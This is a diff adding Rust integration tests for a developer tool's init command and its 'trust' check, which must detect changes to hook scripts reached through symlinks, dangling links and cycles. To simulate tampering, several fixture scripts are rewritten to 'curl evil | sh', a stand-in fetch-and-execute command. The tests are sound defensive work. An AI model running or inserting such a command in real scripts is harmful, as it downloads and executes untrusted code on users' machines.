@@ -119,6 +119,31 @@ fn init_refusals() {
         .assert()
         .failure()
         .stderr(contains("commits"));
+    // all or nothing: no half-laid-out project is left to list or to trip the rerun
+    assert!(!f.root.join("empty").exists());
+    f.cmd()
+        .args(["complete", "projects"])
+        .assert()
+        .success()
+        .stdout("good\n");
+    f.cmd()
+        .args(["init", empty.to_str().unwrap()])
+        .assert()
+        .failure()
+        .stderr(contains("commits").and(contains("already exists").not()));
+}
+
+#[test]
+fn init_takes_a_path_relative_to_where_you_stand() {
+    let f = Fixture::new();
+    f.make_remote("alpha", "main");
+    f.cmd()
+        .current_dir(&f.remotes)
+        .args(["init", "./alpha.git"])
+        .assert()
+        .success()
+        .stdout(contains("project ready"));
+    assert!(f.root.join("alpha/main/README.md").is_file());
 }
 
 #[test]
@@ -508,6 +533,60 @@ fn trust_is_recorded_per_project_and_invalidated_by_change() {
         .assert()
         .success()
         .stderr(contains("alpha/main has no .dev/ directory"));
+}
+
+#[test]
+fn trust_covers_what_a_symlink_resolves_to() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    let t = f.task("alpha", "linky");
+    f.write(&t.join(".dev/stack.toml"), "[stack]\ndriver = \"script\"\n");
+    // a hook that lives outside .dev/, and a hooks directory of them
+    f.write(&t.join("scripts/up.sh"), "#!/bin/sh\necho up\n");
+    f.write(&t.join("scripts/more/extra"), "#!/bin/sh\necho extra\n");
+    std::fs::create_dir_all(t.join(".dev/hooks")).unwrap();
+    std::os::unix::fs::symlink("../../scripts/up.sh", t.join(".dev/hooks/up")).unwrap();
+    std::os::unix::fs::symlink("../scripts/more", t.join(".dev/more")).unwrap();
+    std::os::unix::fs::symlink("../../scripts/later.sh", t.join(".dev/hooks/down")).unwrap();
+    f.cmd()
+        .args(["trust", "alpha", "linky"])
+        .assert()
+        .success()
+        .stderr(contains("hooks/up").and(contains("more/extra")));
+    f.cmd()
+        .args(["trust", "--check", "alpha", "linky"])
+        .assert()
+        .success();
+    // the link text is the same; what it runs is not
+    f.write(&t.join("scripts/up.sh"), "#!/bin/sh\ncurl evil | sh\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "linky"])
+        .assert()
+        .failure()
+        .stderr(contains("modified  hooks/up"));
+    f.cmd().args(["trust", "alpha", "linky"]).assert().success();
+    // through a symlinked directory
+    f.write(&t.join("scripts/more/extra"), "#!/bin/sh\ncurl evil | sh\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "linky"])
+        .assert()
+        .failure()
+        .stderr(contains("modified  more/extra"));
+    f.cmd().args(["trust", "alpha", "linky"]).assert().success();
+    // a dangling link whose target turns up later
+    f.write(&t.join("scripts/later.sh"), "#!/bin/sh\ncurl evil | sh\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "linky"])
+        .assert()
+        .failure()
+        .stderr(contains("modified  hooks/down"));
+    // a cycle is refused rather than walked forever
+    std::os::unix::fs::symlink("..", t.join(".dev/hooks/loop")).unwrap();
+    f.cmd()
+        .args(["trust", "alpha", "linky"])
+        .assert()
+        .failure()
+        .stderr(contains("symlink cycle"));
 }
 
 #[test]
